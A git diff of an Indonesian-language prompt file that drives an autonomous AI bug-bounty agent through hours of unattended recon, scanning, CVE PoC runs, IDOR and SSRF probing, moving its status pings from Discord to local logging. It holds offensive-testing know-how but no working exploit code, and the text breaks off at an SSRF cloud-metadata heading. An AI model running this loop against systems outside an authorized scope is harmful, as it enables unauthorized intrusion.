@@ -7,9 +7,6 @@ argument-hint: "[target] [optional: focus-area-bias]"
 
 Target: `$ARGUMENTS`
 
-## Offload VPS (hemat bandwidth rumah — /walkaway berat recon dan berjalan lama)
-Loop ini menjalankan recon + scanning berkelanjutan selama berjam-jam. **Jalankan di VPS** agar traffic itu tidak lewat jalur rumah: `ssh mudhaxk-vps` → `cd ~/hacking` → `claude` → `/walkaway <target> …`. Semuanya (recon, Caido, browser, sweep ekspansi) berjalan di sisi VPS dengan kebijakan egress (OSINT langsung; target-facing via `$MUDHAXK_PROXY_US`/`$MUDHAXK_PROXY_EU`). Jika harus di Mac, offload sweep Tier-0/ekspansi via `bash vps.sh run "<sweep>"`. Lihat CLAUDE.md → **VPS Hunting Box**.
-
 ## Apa ini (dan BUKAN apa)
 
 **INI BUKAN `/hunt`.**
@@ -19,7 +16,7 @@ Loop ini menjalankan recon + scanning berkelanjutan selama berjam-jam. **Jalanka
 
 Pengguna sudah pergi dari keyboard. Mereka ingin kembali ke salah satu dari dua hasil:
 1. **Daftar finding + lead + catatan akhir sesi komprehensif yang mengatakan "Saya selesai. Ini semua yang saya konfirmasi dan semua yang saya konfirmasi-mati. Ini permukaan residual yang belum diuji (dengan alasan belum diuji)."**
-2. **Ping Discord `-Type input` yang mengatakan "Terblokir di sini, butuh tindakan X persis dari Anda, lalu saya lanjut."**
+2. **Catat input-required (notify.mjs `-Type input`) yang mengatakan "Terblokir di sini, butuh tindakan X persis dari Anda, lalu saya lanjut."**
 
 JANGAN PERNAH hasil berupa: "Saya menguji satu hal, ini berikutnya." Itu hasil /hunt, bukan /walkaway.
 
@@ -35,7 +32,7 @@ Panduan kabur "Append discoveries setiap sub-sesi" di bawah **digantikan** oleh 
 
 **Pada INIT step 0 (sebelum membaca CLAUDE.md target):**
 ```
-Read .claude/skills/on-demand/autonomous-queue/SKILL.md
+Read .claude/skills/autonomous-queue/SKILL.md
 ```
 Terapkan Protocol 3 (Time Budget) segera jika `budget=Xh` ada di $ARGUMENTS — tulis frontmatter ke walkaway-queue.md sebelum langkah INIT lainnya.
 
@@ -50,8 +47,8 @@ Diagram loop dan Initial Queue Construction di bawah tetap otoritatif untuk bent
 - **POC atau GTFO.** Tidak ada PoC end-to-end yang berfungsi = bukan finding. Dokumentasikan lead/primitive terpisah; jangan sebut mereka finding.
 - **Coba lebih keras.** Skill adalah titik awal, bukan kandang. Setelah checklist skill berjalan, Anda punya izin — dan kewajiban — untuk keluar dari skrip.
 - **Catat saat berjalan.** Setiap sub-sesi menulis ke `targets/[target]/notes/`. File walkaway-queue (di bawah) adalah tulang punggung pemulihan compaction.
-- **Check-in periodik adalah pembaruan status, bukan sinyal berhenti.** Setiap 5 sub-sesi ATAU setiap 60 menit wallclock (mana dulu), ping Discord `-Type session` dengan: hipotesis diuji, jumlah lead/primitive/finding, kedalaman antrean, item berikutnya. Lalu lanjutkan.
-- **KEEP-AWAKE (wajib saat mulai).** Sebelum tick pertama, spawn `nohup caffeinate -i -t <budget_seconds> &` sepanjang budget (idempoten via `targets/[target]/notes/keepawake.pid`; kill+rm saat stop) — jika tidak host idle-sleep selama jeda, menjatuhkan soket API, dan menghentikan loop sampai dibangunkan fisik. Pada baterai dengan budget panjang, beri tahu pengguna untuk mencolokkan (`sudo pmset -c disablesleep 1`). Aturan + cuplikan lengkap: skill autonomous-queue → "Keep-awake".
+- **Check-in periodik adalah pembaruan status, bukan sinyal berhenti.** Setiap 5 sub-sesi ATAU setiap 60 menit wallclock (mana dulu), catat status (notify.mjs `-Type session`) dengan: hipotesis diuji, jumlah lead/primitive/finding, kedalaman antrean, item berikutnya. Lalu lanjutkan.
+- **KEEP-AWAKE (opsional, hanya macOS).** Jika `command -v caffeinate` ada, spawn `nohup caffeinate -i -t <budget_seconds> &` sepanjang budget (idempoten via `targets/[target]/notes/keepawake.pid`; kill+rm saat stop) agar host tidak idle-sleep saat loop berjalan. Di Linux/Windows lewati langkah ini (atur daya manual bila perlu). Aturan lengkap: skill autonomous-queue → "Keep-awake".
 
 ## Mode Cakupan (Opus 4.8+ — berlaku untuk setiap sub-sesi)
 
@@ -81,11 +78,11 @@ Setiap sub-sesi adalah pemanggilan `/hunt`, jadi Coverage Mode /hunt mengaturnya
 │        - 30-59% post-FP    → Residue (if first attempt) OR  │
 │                              Exhausted (if second attempt)  │
 │        - <30% / no signal  → Exhausted with reason          │
-│        - hard blocker      → Blocked, Discord -Type input   │
+│        - hard blocker      → Blocked, notify.mjs `-Type input`   │
 │   4. Append discoveries from this sub-session to queue      │
 │      (new endpoints found → new hypotheses; quirks observed │
 │       → custom-probe hypotheses; etc.)                      │
-│   5. Every 5 sub-sessions: Discord status ping              │
+│   5. Every 5 sub-sessions: status ping lokal (notify.mjs)              │
 │      (include Residue depth in the ping)                    │
 │   6. Every 3 sub-sessions: /compact to keep cache warm      │
 │   7. If Pending non-empty AND no hard blocker → GOTO 1      │
@@ -96,7 +93,7 @@ Setiap sub-sesi adalah pemanggilan `/hunt`, jadi Coverage Mode /hunt mengaturnya
 │  10. If expansion adds entries → GOTO 1                     │
 │  11. If 3 consecutive expansion cycles add zero entries     │
 │      AND Residue is empty                                   │
-│      → write final walkaway-end note → Discord ping → STOP  │
+│      → write final walkaway-end note → catat input-required → STOP  │
 └─────────────────────────────────────────────────────────────┘
 ```
 
@@ -110,16 +107,16 @@ Pertahankan di `targets/[target]/notes/walkaway-queue.md`. **Nama file ini kanon
 # Walkaway queue — [target] — started [YYYY-MM-DD HH:MM]
 
 ## Pending (sorted by hypothesis quality score, highest first)
-- [ ] [Q=8] auth-sweep on /api/auth/login — POST username|password — JWT analysis (skill: auth-sweep)
-- [ ] [Q=7] graphql IDOR on Horizon socialLogin(missingInformation) — cross-customer link via OAuth token reuse (skill: graphql-recon, idor-sweep)
-- [ ] [Q=6] race condition: applyCodeToBasket vs checkout (skill: race-conditions)
+- [ ] [Q=8] auth testing on /api/auth/login — POST username|password — JWT analysis (skill: auth-surface-enum)
+- [ ] [Q=7] graphql IDOR on Horizon socialLogin(missingInformation) — cross-customer link via OAuth token reuse (skill: graphql-recon)
+- [ ] [Q=6] race condition: applyCodeToBasket vs checkout (teknik: race)
 - ...
 
 ## In progress
-- [~] [started 14:32] [Q=8] auth-sweep on /api/auth/login
+- [~] [started 14:32] [Q=8] auth testing on /api/auth/login
 
 ## Residue (weak signal 30-59% post-FP-filter — must retry with DIFFERENT angle before exhausting)
-- [?] [first=14:48 score=42%] graphql IDOR on socialLogin — original angle: direct customerId swap. Next angle MUST differ: try via OAuth token reuse, or via aliased mutation, or via header smuggling. Skill rotation: graphql-recon was used; try idor-sweep or race-conditions next.
+- [?] [first=14:48 score=42%] graphql IDOR on socialLogin — original angle: direct customerId swap. Next angle MUST differ: try via OAuth token reuse, or via aliased mutation, or via header smuggling. Skill rotation: graphql-recon was used; try recon or response-comparator next.
 - [?] [first=15:12 score=51%] /api/users/{id}/avatar — original angle: ID enum returned 200 but body identical to own. Next angle: try POST/PUT for write IDOR, or content-type tunnel, or X-HTTP-Method-Override.
 
 ## Exhausted (with reason — never re-test these without new context)
@@ -128,7 +125,7 @@ Pertahankan di `targets/[target]/notes/walkaway-queue.md`. **Nama file ini kanon
 - [x] resetPassword Apple-pattern (token + cross-username) — token-username binding validated, INVALID_DATA
 - ...
 
-## Blocked (waiting on user — Discord pinged, moved on without waiting)
+## Blocked (waiting on user — input-required recorded, moved on without waiting)
 - [!] OAuth-required social-login test — needs Google account setup (pinged 14:48)
 - [!] Live order checkout for cancelOrder IDOR — needs payment card, refused on principle
 
@@ -161,7 +158,7 @@ Ketika /walkaway mulai pada target:
 2. **Baca semua `targets/[target]/notes/`** untuk catatan akhir sesi sebelumnya — lanjutkan thread terbuka, failure-patterns sebelumnya, lead sebelumnya.
 3. **Baca `targets/[target]/cache/techniques/*.md`** — JANGAN uji ulang sudut terkonfirmasi-mati kecuali konteks aplikasi berubah.
 4. **Baca leads/, primitives/, findings/ yang ada** — apa pun yang belum dipromosikan adalah fair game untuk diserang ulang.
-5. **Jika pengguna memberikan focus-area bias** (`/walkaway thg auth`), seed puncak antrean dengan hipotesis auth-sweep. Jika tidak, default ke urutan di "Skill Rotation" di bawah.
+5. **Jika pengguna memberikan focus-area bias** (`/walkaway thg auth`), seed puncak antrean dengan hipotesis auth testing. Jika tidak, default ke urutan di "Skill Rotation" di bawah.
 5.5. **Jalankan Tier-0 Mandatory Baseline DULU** — sebelum rotasi skill apa pun, eksekusi tiga kelas Tier-0 (`/recon`, skill `dork`, skill `frontend-analysis`) per Surface Expansion Ladder. Ini mengisi inventaris host + inventaris endpoint + inventaris SPA yang menjadi dependensi hipotesis hilir. Outputnya di-harvest ke Pending via Protocol 1. Melewati salah satunya di INIT berarti rotasi skill hilir menguji permukaan yang tidak sepenuhnya dilihat.
 6. **Jalankan pre-load rotasi skill** — untuk setiap skill on-demand dalam daftar rotasi, bangun setidaknya SATU hipotesis kualitas-≥4 untuk target ini. Jika tidak dapat membangunnya untuk rotasi, tandai skill itu "N/A on this target" di antrean dengan alasan. (Jangan muat skill dulu — hanya sketsa hipotesis. Skill dimuat lazy saat hipotesisnya muncul.)
 7. **Tambahkan hipotesis area fokus CLAUDE.md** — spesialisasi Mudhaxk (auth lifecycle, IDOR pada objek akun, state corruption, privesc, mass assignment).
@@ -172,29 +169,29 @@ Hasilnya adalah antrean dengan 10–30 entri awal.
 
 Untuk setiap target, brainstorm setidaknya satu hipotesis kualitas-≥4 dari masing-masing skill ini. Lewati skill HANYA ketika Anda benar-benar tidak dapat membangun hipotesis (mis. tidak ada GraphQL → lewati graphql-recon).
 
-1. `auth-sweep` — login, OTP, session, token, 2FA, password reset
-2. `idor-sweep` — objek akun, batch ops, exports, org/team
-3. `graphql-recon` — JIKA /graphql atau serupa ada
-4. `race-conditions` — setiap endpoint pengubah state
-5. `privesc` — fitur terikat role, mass assignment
-6. `chain-protocol` + `ato-chains` — ketika ≥2 primitive ada
-7. `frontend-analysis` — setiap target, sebelum exploit
-8. `p4-sweep` — quick wins
-9. Target-specific: `auth-surface-enum`, `tenant-enum`, `subdomain-takeover`, `github-leak-hunt`, `historical-recon`, `dork`, `acquisitions-enrichment`
+1. `recon` + `frontend-analysis` — inventaris permukaan & endpoint (Tier-0)
+2. `auth-surface-enum` — permukaan auth/OIDC/SSO, login, OTP, session, token
+3. `js-recon` — endpoint & secret dari bundle JS
+4. `graphql-recon` — JIKA /graphql atau serupa ada
+5. `dork` + `historical-recon` — OSINT & URL historis
+6. `attack-surface-expansion` — ekspansi beyond-JS
+7. `caido` — replay/provenance request
+8. `email-inbox` — alur OTP/email
+9. Target-specific: `ct-enum`, `acquisitions-enrichment`, `dork`, `target-startup-routine`
 
 ## Hard Blockers — SATU-SATUNYA alasan berhenti untuk pengguna
 
-Ini adalah SATU-SATUNYA alasan mengirim ping Discord `-Type input` DAN menandai entri antrean blocked. Apa pun selain ini: Anda terus jalan, Anda menemukan jalan keluar, Anda lewati dan lanjut.
+Ini adalah SATU-SATUNYA alasan mengirim catat input-required (notify.mjs `-Type input`) DAN menandai entri antrean blocked. Apa pun selain ini: Anda terus jalan, Anda menemukan jalan keluar, Anda lewati dan lanjut.
 
 | Blocker | Tindakan |
 |--------|--------|
-| Pembuatan akun di balik reCAPTCHA yang tidak dilewati API | ping `-Type input` dengan URL signup persis + role + email; tandai blocked; lanjut ke berikutnya |
-| Alur OAuth membutuhkan interaksi akun Google/Apple/Microsoft nyata (consent screen, browser flow) | ping `-Type input`; lewati |
-| Info pembayaran manual diperlukan (test order butuh kartu nyata) | ping `-Type input`; lewati; atau andalkan kartu uji yang diberikan pengguna jika ada di CLAUDE.md |
-| IP-banned oleh WAF dan tidak ada VPS tersedia | ping `-Type input` meminta VPS spin-up; lewati ke pekerjaan disk-only / non-IP-bound |
-| Tindakan destruktif pada resource bersama (mis. benar-benar akan drop tabel produksi, hapus data pelanggan nyata) | ping `-Type input` dengan outline PoC persis; lewati; tinjau ulang saat pengguna mengotorisasi |
-| Pengetahuan spesifik pengguna diperlukan (mis. "apa customer ID korban nyata yang Anda punya izin untuk uji") | ping `-Type input`; lewati |
-| Tool benar-benar hilang DAN tidak dapat diganti (mis. butuh ZAP active scan untuk bukti XSS non-trivial) | ping `-Type input` meminta instal tool; lewati |
+| Pembuatan akun di balik reCAPTCHA yang tidak dilewati API | catat `-Type input` (notify.mjs) dengan URL signup persis + role + email; tandai blocked; lanjut ke berikutnya |
+| Alur OAuth membutuhkan interaksi akun Google/Apple/Microsoft nyata (consent screen, browser flow) | catat `-Type input` (notify.mjs); lewati |
+| Info pembayaran manual diperlukan (test order butuh kartu nyata) | catat `-Type input` (notify.mjs); lewati; atau andalkan kartu uji yang diberikan pengguna jika ada di CLAUDE.md |
+| IP-banned oleh WAF | catat input-required (`notify.mjs -Type input`) meminta operator memilih: tunggu blokir clear, lanjut ke pekerjaan disk-only/non-IP-bound, atau pivot target; lewati ke pekerjaan disk-only / non-IP-bound |
+| Tindakan destruktif pada resource bersama (mis. benar-benar akan drop tabel produksi, hapus data pelanggan nyata) | catat `-Type input` (notify.mjs) dengan outline PoC persis; lewati; tinjau ulang saat pengguna mengotorisasi |
+| Pengetahuan spesifik pengguna diperlukan (mis. "apa customer ID korban nyata yang Anda punya izin untuk uji") | catat `-Type input` (notify.mjs); lewati |
+| Tool benar-benar hilang DAN tidak dapat diganti (mis. butuh ZAP active scan untuk bukti XSS non-trivial) | catat `-Type input` (notify.mjs) meminta instal tool; lewati |
 
 **Ini BUKAN blocker (terus jalan):**
 - Checklist skill habis → muat skill berikutnya, ATAU keluar skrip dengan probe kustom
@@ -213,25 +210,25 @@ Ketika antrean kosong (setiap entri exhausted/blocked/promoted), jalankan ini se
 Tiga kelas ini adalah fondasi cakupan attack-surface. Mereka berjalan tanpa syarat pada setiap putaran /walkaway di INIT (sebelum rotasi skill) dan lagi setiap kali antrean kosong (sebelum Tier-A). Tidak dapat dilewati.
 
 1. **`/recon`** — perintah slash recon. Subdomain enum, port-scan-via-DNS, fingerprinting teknologi, baseline sitemap. Menghasilkan inventaris host yang diuji loop lainnya. → memanggil `.claude/commands/recon.md`
-2. **`dork`** — dorking terstruktur Yandex/Google/Bing. File terekspos, halaman error, config bocor, snapshot terarsip, referensi GitHub, parameter di string URL. → `Read .claude/skills/on-demand/dork/SKILL.md`
-3. **`frontend-analysis`** — setiap SPA yang dapat dijangkau di setiap host in-scope. Ekstraksi endpoint, key hardcoded, penemuan sink, enumerasi path admin, harvest CSP sebagai efek samping. → `Read .claude/skills/on-demand/frontend-analysis/SKILL.md`
+2. **`dork`** — dorking terstruktur Yandex/Google/Bing. File terekspos, halaman error, config bocor, snapshot terarsip, referensi GitHub, parameter di string URL. → `Read .claude/skills/dork/SKILL.md`
+3. **`frontend-analysis`** — setiap SPA yang dapat dijangkau di setiap host in-scope. Ekstraksi endpoint, key hardcoded, penemuan sink, enumerasi path admin, harvest CSP sebagai efek samping. → `Read .claude/skills/frontend-analysis/SKILL.md`
 
 Setelah setiap kelas Tier-0 berjalan, harvest temuannya ke Pending via Protocol 1 (Discovery Harvest). Jika kelas Tier-0 benar-benar tidak dapat berjalan (tool hilang, host tak terjangkau, tidak ada SPA di host in-scope mana pun), dokumentasikan alasannya secara eksplisit di audit artefak kelas ekspansi catatan akhir walkaway. Jika tidak: jalankan, harvest, lalu lanjut ke Tier-A.
 
 Tier-0 adalah realisasi operasional dari ekspektasi pengguna bahwa menambahkan `/recon /dork /frontend-analysis` ke perintah /walkaway meningkatkan attack surface. Sintaks itu sebelumnya diabaikan; ladder ini sekarang menjamin perilaku yang sama secara struktural pada setiap pemanggilan.
 
 **Tier-A (sinyal-per-jam tertinggi — berjalan setelah Tier-0):**
-1. **`source-code-review`** — jika ada repo source in-scope yang publik (GitHub/GitLab). Shallow-clone, ekstraksi route-table, sweep secret seluruh riwayat, semgrep + SAST spesifik bahasa, loop variant-analysis GHSA, diff-sejak-rilis-terakhir. Whitebox menemukan kelas bug yang fuzz JS blackbox lewatkan. Menghasilkan hipotesis baru untuk didorong ke antrean. → `Read .claude/skills/on-demand/source-code-review/SKILL.md`
-2. **`attack-surface-expansion`** — pivot komprehensif 15-fase web-surface-beyond-JS. Bundle JS Wayback terarsip (endpoint deprecated), `.well-known/`, RE mobile/Electron/extension, koleksi Postman/Swagger publik, forensik cookie+CSP, kebocoran file backup/config (`.git/`, `.env`), content-negotiation + method-override, HTTP/2 + smuggling, WebSocket/SSE, pengambilalihan aset cloud (S3/Azure/GCP), kebocoran crash-reporter DSN, infra email (DMARC/SPF/DKIM), riwayat DNS, enumerasi versi API. Banyak fase menghasilkan **finding yang dapat dikirim terpisah** (S3 takeover, subdomain dangling, DMARC). → `Read .claude/skills/on-demand/attack-surface-expansion/SKILL.md`
-3. **`web3-source-review`** — jika target memiliki smart contract (ekosistem Solidity/Vyper/Rust/Move). slither + mythril + echidna + alur foundry + mining korpus audit (solodit/code4rena). → `Read .claude/skills/on-demand/web3-source-review/SKILL.md`
+1. **Source review manual** — jika ada repo source in-scope yang publik (GitHub/GitLab). Shallow-clone, ekstraksi route-table, sweep secret seluruh riwayat, semgrep/SAST, diff-sejak-rilis-terakhir. Whitebox menemukan kelas bug yang fuzz JS blackbox lewatkan. Menghasilkan hipotesis baru untuk didorong ke antrean.
+2. **`attack-surface-expansion`** — pivot komprehensif 15-fase web-surface-beyond-JS. Bundle JS Wayback terarsip (endpoint deprecated), `.well-known/`, RE mobile/Electron/extension, koleksi Postman/Swagger publik, forensik cookie+CSP, kebocoran file backup/config (`.git/`, `.env`), content-negotiation + method-override, HTTP/2 + smuggling, WebSocket/SSE, pengambilalihan aset cloud (S3/Azure/GCP), kebocoran crash-reporter DSN, infra email (DMARC/SPF/DKIM), riwayat DNS, enumerasi versi API. Banyak fase menghasilkan **finding yang dapat dikirim terpisah** (S3 takeover, subdomain dangling, DMARC). → `Read .claude/skills/attack-surface-expansion/SKILL.md`
+3. **Review smart contract manual** — jika target memiliki smart contract (ekosistem Solidity/Vyper/Rust/Move): slither + mythril + echidna + foundry.
 
 **Tier-B (ekspansi bernuansa recon yang ada):**
-4. **`/cve [target]`** — scan CVE tech stack yang di-fingerprint. Muat `cve-hunter/SKILL.md`. Suapkan semua tech + versi yang ditemukan di Tier-0 (dari fingerprint tech `/recon` dan global JS `frontend-analysis`). Jalankan Phases 1-7 secara otonom — fingerprint → konfirmasi versi → lookup NVD → verifikasi nuclei → run PoC → integrasi BB. CVE CVSS ≥7.0 apa pun dengan PoC terkonfirmasi langsung ke `findings/` + ping Discord dan merupakan finding yang dapat dikirim terpisah. JANGAN lipat ke gadget. Jalankan sekali per putaran walkaway (bukan setiap tick).
+4. **`/cve [target]`** — scan CVE tech stack yang di-fingerprint. Suapkan semua tech + versi yang ditemukan di Tier-0 (dari fingerprint tech `/recon` dan global JS `frontend-analysis`). Jalankan Phases 1-7 secara otonom — fingerprint → konfirmasi versi → lookup NVD → verifikasi nuclei → run PoC → integrasi BB. CVE CVSS ≥7.0 apa pun dengan PoC terkonfirmasi langsung ke `findings/` + notifikasi lokal (notify.mjs) dan merupakan finding yang dapat dikirim terpisah. JANGAN lipat ke gadget. Jalankan sekali per putaran walkaway (bukan setiap tick).
 5. **`/dork`** — Yandex/Google untuk target. Permukaan terekspos, subdomain, file bocor, halaman error dengan stack trace, parameter di query string URL, referensi GitHub, kebocoran Pastebin, versi terarsip.
 6. **`frontend-analysis`** (jalankan ulang jika belum lama OR jika route HTML/SPA baru ditemukan) — tarik semua JS, beautify, grep endpoint/secret/sink/path admin.
-7. **`tenant-enum` / `ct-enum`** — certificate-transparency, rapiddns, crt.sh untuk subdomain brand/tenant tambahan.
-8. **`subdomain-takeover`** — record DNS mengarah ke layanan pihak ketiga mati.
-9. **`github-leak-hunt`** — code search untuk token bocor, dokumen internal, kredensial hardcoded.
+7. **Enumerasi tenant / `ct-enum`** — certificate-transparency, rapiddns, crt.sh untuk subdomain brand/tenant tambahan.
+8. **Subdomain takeover (manual)** — record DNS mengarah ke layanan pihak ketiga mati.
+9. **GitHub leak search (manual)** — code search untuk token bocor, dokumen internal, kredensial hardcoded.
 10. **`historical-recon`** — wayback / archive untuk endpoint rentan lama yang mungkin masih resolve.
 11. **`acquisitions-enrichment`** — apakah perusahaan induk baru-baru ini mengakuisisi sesuatu? Brand yang diakuisisi sering memiliki auth lebih lemah.
 12. **Parsing CSP `connect-src` / response-header** — setiap response dari target memiliki header CSP yang menamai host backend, API gateway, CDN edge. Parse semuanya; setiap host bernama adalah attack surface baru.
@@ -289,14 +286,14 @@ Lanjutkan setelah /compact: baca ulang file antrean, temukan entri in-progress (
 
 1. **Budget terpakai:** `elapsed_seconds >= budget_seconds` — waktu yang dikontrak telah digunakan. INI adalah terminator utama. Budget adalah kontrak wall-clock; finding selama budget adalah output, bukan kondisi terminasi.
 2. **Flag `stop-on-finding=PX` aktif DAN finding PX-atau-lebih telah dikonfirmasi validator + triager** — pengguna memilih terminasi dini pada temuan besar.
-3. **Kegagalan environment katastrofik** — target offline 30+ menit, akun banned, harness tak dapat dipulihkan. Dalam hal ini ping `-Type input` pengguna dan JEDA loop, jangan diam-diam berhenti.
+3. **Kegagalan environment katastrofik** — target offline 30+ menit, akun banned, harness tak dapat dipulihkan. Dalam hal ini catat `-Type input` (notify.mjs) pengguna dan JEDA loop, jangan diam-diam berhenti.
 4. **User explicit abort.**
 
 **DILARANG sebagai alasan terminasi:**
 - "P2 finding ditulis, waktunya wrap up" — DIHAPUS. Menemukan P2 di jam 2 dari budget 4h TIDAK menutup kontrak. 2 jam tersisa bisa menghasilkan P2/P1 lain. Anchor: 2026-05-09 browserstack r2 — keluar di 63.7% setelah P2 aktif. Keputusan salah.
 - "Antrean kosong + saya rasa sudah mencakup semuanya" — dorong lebih banyak hipotesis, jalankan kelas ekspansi berikutnya.
 - "Tier-A selesai" / "Substantive exhaustion" / "Low ROI" / "Diminishing returns" — bail yang didandani sebagai kelelahan.
-- Hard blocker — ini tidak menghentikan loop. Mereka memicu ping `-Type input`; loop pivot ke pekerjaan lain yang tidak terblokir di antrean dan terus sampai waktu habis.
+- Hard blocker — ini tidak menghentikan loop. Mereka memicu catat `-Type input` (notify.mjs); loop pivot ke pekerjaan lain yang tidak terblokir di antrean dan terus sampai waktu habis.
 
 Jika berhenti per kondisi 1 (budget terpakai), validasi cakupan artefak Protocol 4 dulu:
 
@@ -332,15 +329,14 @@ For each of the 13 expansion classes (per autonomous-queue Protocol 4 matrix), s
 
 | Class | Status | Artifact path | If skipped: alternatives tried |
 |-------|--------|---------------|--------------------------------|
-| source-code-review | ran/blocked-genuinely | notes/source-review-<repo>-<date>.md | (alt-1, alt-2, alt-3 if blocked) |
+| source-review (manual) | ran/blocked-genuinely | notes/source-review-<repo>-<date>.md | (alt-1, alt-2, alt-3 if blocked) |
 | attack-surface-expansion | ... | notes/attack-surface-expansion-<date>.md | ... |
-| web3-source-review | ... | ... | ... |
 | cve-scan | ran/skipped | targets/[target]/cve-records/[target].md | (reason if skipped — tech unknown, no CVEs in NVD) |
 | dork | ... | ... | ... |
 | frontend-analysis (re-run) | ... | one file per SPA host | ... |
 | ct-enum | ... | ... | ... |
-| subdomain-takeover | ... | ... | ... |
-| github-leak-hunt | ... | ... | ... |
+| subdomain-takeover (manual) | ... | ... | ... |
+| github leak search (manual) | ... | ... | ... |
 | historical-recon | ... | ... | ... |
 | acquisitions-enrichment | ... | ... | ... |
 | CSP harvest | ... | ... | ... |
@@ -361,11 +357,11 @@ If any row says "skipped" or "low ROI" or "covered" without a path AND without 3
 ## Time spent
 [wallclock]
 
-## Discord pings sent
+## Notifikasi / input-required tercatat
 [list]
 ```
 
-Lalu kirim ping Discord `-Type session` dengan ringkasan yang sama.
+Lalu kirim catat status (notify.mjs `-Type session`) dengan ringkasan yang sama.
 
 **Jika berjalan di dalam `/loop` (mode wakeup otonom):** Sebelum wakeup `/loop` berikutnya dimulai, INIT wakeup berikutnya WAJIB memanggil `/compact` untuk membuang riwayat percakapan putaran yang baru selesai. Artefak disk (walkaway-queue.md, notes/, findings/, leads/) mempertahankan semua state material — riwayat percakapan adalah overhead murni pasca-walkaway-end. Ini adalah padanan autonomous-loop dari `/clear` di antara putaran walkaway interaktif; `/compact` adalah satu-satunya alat penyusut konteks yang tersedia mid-loop, dan melewatinya membawa seluruh riwayat putaran ke putaran berikutnya, menggandakan biaya lintas putaran. Langkah wajib, bukan opsional.
 
@@ -373,7 +369,7 @@ Lalu kirim ping Discord `-Type session` dengan ringkasan yang sama.
 
 Lalu berhenti.
 
-## Ping Discord Sepanjang Loop
+## Notifikasi (`notify.mjs`) Sepanjang Loop
 
 | Kapan | Tipe | Konten |
 |------|------|---------|
@@ -384,7 +380,7 @@ Lalu berhenti.
 | Setiap sub-sesi ke-5 OR setiap 60 menit | `session` | status: kedalaman antrean, jumlah lead/finding, item saat ini, rasa ETA |
 | Walkaway benar-benar berakhir | `session` | ringkasan penuh per "Final Walkaway-End Note" |
 
-Status ping BUKAN sinyal berhenti. Itu agar pengguna dapat melirik Discord dan merasa Anda masih bekerja tanpa menginterupsi.
+Status ping BUKAN sinyal berhenti. Itu hanya pembaruan lokal (stdout/log `notify.mjs`) agar operator dapat memantau bahwa Anda masih bekerja tanpa menginterupsi.
 
 ## Argument Parsing
 
@@ -411,9 +407,9 @@ Per semantik fresh-vs-extend autonomous-queue Protocol 3.
 
 ## Sekarang Eksekusi
 
-0. **Muat skill autonomous-queue** — `Read .claude/skills/on-demand/autonomous-queue/SKILL.md`. Ini wajib sebelum langkah lain. Parse `$ARGUMENTS` untuk token `budget=Xh`.
+0. **Muat skill autonomous-queue** — `Read .claude/skills/autonomous-queue/SKILL.md`. Ini wajib sebelum langkah lain. Parse `$ARGUMENTS` untuk token `budget=Xh`.
 1. **Periksa resumption** — jika `targets/<target>/notes/REMAINING.md` ada dari budget-exit sebelumnya, awali entri Pending-nya ke antrean baru dan hapus REMAINING.md.
-1.5. **Gerbang EV pre-flight (tolak peluncuran EV rendah).** Sebelum membaca CLAUDE.md target atau membangun antrean, pindai `targets/<target>/notes/walkaway-end-*.md`. Jika catatan akhir walkaway dari 7 hari terakhir ada DAN tidak ada yang berikut berubah sejak catatan itu: (a) artefak baru di `leads/`, `primitives/`, atau `findings/`; (b) kredensial / cookie sesi / token OAuth baru ditangkap (catatan di `notes/` menyebut artefak auth baru); (c) host in-scope baru ditambahkan ke CLAUDE.md target; (d) repo source publik baru ditemukan; (e) arahan pengguna eksplisit untuk menyerang ulang permukaan yang sama — maka peluncuran adalah **EV rendah** dan putaran sebelumnya sudah menghabiskan ruang hipotesis yang tersedia. Tindakan: kirim ping Discord `-Type input` dengan pesan "Last walkaway exhausted this target on <date>. Nothing material has changed. Recommend `/pick-target` or `/rank-targets` for a higher-EV target. Override by re-running with `force` flag." Tulis `targets/<target>/notes/walkaway-queue.md` yang hanya berisi frontmatter `terminated_reason: pre-flight_low_ev_refusal` dan keluar. **Bypass:** `/walkaway <target> force budget=Xh` melewati gerbang ini. (Menerapkan aturan disiplin output "skip rounds destined to NEG" dari tinjauan optimasi token 2026-05-10.)
+1.5. **Gerbang EV pre-flight (tolak peluncuran EV rendah).** Sebelum membaca CLAUDE.md target atau membangun antrean, pindai `targets/<target>/notes/walkaway-end-*.md`. Jika catatan akhir walkaway dari 7 hari terakhir ada DAN tidak ada yang berikut berubah sejak catatan itu: (a) artefak baru di `leads/`, `primitives/`, atau `findings/`; (b) kredensial / cookie sesi / token OAuth baru ditangkap (catatan di `notes/` menyebut artefak auth baru); (c) host in-scope baru ditambahkan ke CLAUDE.md target; (d) repo source publik baru ditemukan; (e) arahan pengguna eksplisit untuk menyerang ulang permukaan yang sama — maka peluncuran adalah **EV rendah** dan putaran sebelumnya sudah menghabiskan ruang hipotesis yang tersedia. Tindakan: kirim catat input-required (notify.mjs `-Type input`) dengan pesan "Last walkaway exhausted this target on <date>. Nothing material has changed. Recommend `/pick-target` or `/rank-targets` for a higher-EV target. Override by re-running with `force` flag." Tulis `targets/<target>/notes/walkaway-queue.md` yang hanya berisi frontmatter `terminated_reason: pre-flight_low_ev_refusal` dan keluar. **Bypass:** `/walkaway <target> force budget=Xh` melewati gerbang ini. (Menerapkan aturan disiplin output "skip rounds destined to NEG" dari tinjauan optimasi token 2026-05-10.)
 2. Baca `targets/<target>/CLAUDE.md` dan semua `notes/` sebelumnya.
 3. **Muat pustaka teknik (Protocol 7a)** — baca `.claude/techniques/INDEX.md` dan file kelas bug yang cocok dengan tech stack + area fokus target ini. Sintesis hipotesis turunan teknik (resep + applies-when match → hipotesis spesifik target). Hipotesis ini mendapat kualitas +2 (resep terbukti). Mereka menyuapkan konstruksi antrean di langkah 4.
 4. Bangun antrean hipotesis awal per "Initial Queue Construction" — menerapkan Protocol 2 (Realism Gate) pada setiap entri sebelum masuk Pending. **Jika flag `chain-first` diberikan:** terapkan Protocol 6 (Chain-First Mode) PERTAMA — hipotesis chain di-seed sebelum hipotesis rotasi skill mana pun. Lalu hipotesis turunan teknik (Protocol 7a). Lalu hipotesis rotasi skill.
@@ -443,44 +439,44 @@ Sebelum mengakhiri sesi, bersihkan `_tmp/`:
 
 ## Server Interaksi OOB
 
-`https://mudhaxk-oob.fly.dev/<namespace>/<id>` — deteksi blind selama hunting otonom. Gunakan kapan pun payload aktif tanpa output terlihat.
+`${OOB_BASE_URL}/<namespace>/<id>` — deteksi blind selama hunting otonom. Gunakan kapan pun payload aktif tanpa output terlihat.
 
 **Contoh penggunaan saja — bukan daftar lengkap. Sesuaikan dengan target dan probe spesifik Anda.**
 
 ### Redirect SSRF (penggunaan walkaway paling umum)
 ```
 # Probe cloud metadata
